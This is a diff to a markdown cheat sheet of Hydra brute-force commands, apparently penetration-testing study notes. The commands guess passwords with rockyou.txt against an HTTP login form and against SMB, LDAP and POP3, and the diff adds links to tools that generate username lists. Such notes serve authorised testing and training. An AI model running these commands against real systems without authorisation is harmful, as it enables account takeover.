@@ -1,3 +1,5 @@
+# Hydra
+
 ### http-post-form
 `hydra -l name -P rockyou.txt $ip http-post-form "/login:username=^USER^&password=^PASS^:F=incorrect" -V`
 
@@ -23,5 +25,10 @@ The trick here is to separately set the IP and PATH
 ### SMB, LDAP, POP3
 `hydra -L users.txt -P rockyou.txt $ip smb/ldap2/pop3 -V -f`
 
+# Build username list
+* https://github.com/A1vinSmith/OSCP-PWK/blob/master/HackTheBox/Windows/Active%20Directory/Sauna/README.md#username-anarchy-from-website-as-source
+* https://github.com/A1vinSmith/username-anarchy?organization=A1vinSmith&organization=A1vinSmith
+
 ### Tips
 Try ZAP, Burp or Wfuzz as backup
+
